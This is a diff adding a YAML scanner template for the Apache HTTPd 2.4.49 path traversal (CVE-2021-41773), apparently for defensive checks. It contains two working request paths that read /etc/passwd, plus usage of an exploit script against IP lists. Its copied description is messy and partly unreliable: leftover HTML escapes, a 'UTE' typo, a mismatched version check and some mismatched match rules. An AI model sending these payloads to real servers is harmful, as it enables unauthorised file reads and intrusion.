@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-6359'
+Name: 'Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）'
+CVEId: 'CVE-2021-41773'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/icons/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2021-41773%3C/h1%3E
+  %3Cp%3EApache 2.4.49的路径穿越%3C/p%3E
+  %3Cp%3E%3Ca href="https://ubuntu.com/security/CVE-2021-41773"%3Ehttps://ubuntu.com/security/CVE-2021-41773%3C/a%3E%3C/p%3E
+  %3Ch3%3E受影响基地（时间：2021年10月6日22：49）%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719742036903979.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E### IP
+  python3 CVE-2021-41773.py -i 10.10.10.10 -s
+  ### List of ips 
+  python3 CVE-2021-41773.py -l /home/ac1d/Documents/code/python/CVE-2021-41773/ips.txt -s
+  %3C/pre%3E
+  %3Ch3%3E屏幕截图%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719742038760139.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E检查Apach版本%3C/h3%3E
+  %3Cp%3Euser@server2：~$ apachectl -v%3C/p%3E
+  %3Cp%3E服务器版本：Apache/2.4.29（Ubuntu）%3C/p%3E
+  %3Cp%3E服务器构建： 2022-03- 16 T16：53：42%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3E# Dockerfile%3C/h1%3E
+  %3Cp%3E运行%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ docker build -t apache_poc .
+  $ docker run -dit --name apache_poc_server -p 81:80 apache_poc
+  ### Stop
+  docker stop apache_poc_server
+  %3C/pre%3E
+  %3Cp%3E读取文件%3C/p%3E
+  %3Cp%3E已知路径%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -s --pat
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12692）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112692
+  https://github.com/puckiestyle/CVE-2021-41773
+  https://ubuntu.com/security/CVE-2021-41773
+  https://ubuntu.com/security/CVE-2021-41773%3C/a%3E%3C/p%3E
+  https://github.com/itsecurityco/CVE-2021-41773
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+    Description: |
+      【语料描述】Apache HTTPd 2.4.49 路径穿越与命令执行漏洞（CVE-2021-41773）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2021-41773%3C/h1%3E
+      %3Cp%3EApache 2.4.49的路径穿越%3C/p%3E
+      %3Cp%3E%3Ca href="https://ubuntu.com/security/CVE-2021-41773"%3Ehttps://ubuntu.com/security/CVE-2021-41773%3C/a%3E%3C/p%3E
+      %3Ch3%3E受影响基地（时间：2021年10月6日22：49）%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719742036903979.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E### IP
+      python3 CVE-2021-41773.py -i 10.10.10.10 -s
+      ### List of ips 
+      python3 CVE-2021-41773.py -l /home/ac1d/Documents/code/python/CVE-2021-41773/ips.txt -s
+      %3C/pre%3E
+      %3Ch3%3E屏幕截图%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719742038760139.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E检查Apach版本%3C/h3%3E
+      %3Cp%3Euser@server2：~$ apachectl -v%3C/p%3E
+      %3Cp%3E服务器版本：Apache/2.4.29（Ubuntu）%3C/p%3E
+      %3Cp%3E服务器构建： 2022-03- 16 T16：53：42%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3E# Dockerfile%3C/h1%3E
+      %3Cp%3E运行%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ docker build -t apache_poc .
+      $ docker run -dit --name apache_poc_server -p 81:80 apache_poc
+      ### Stop
+      docker stop apache_poc_server
+      %3C/pre%3E
+      %3Cp%3E读取文件%3C/p%3E
+      %3Cp%3E已知路径%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -s --pat
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12692）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12692)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12692). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
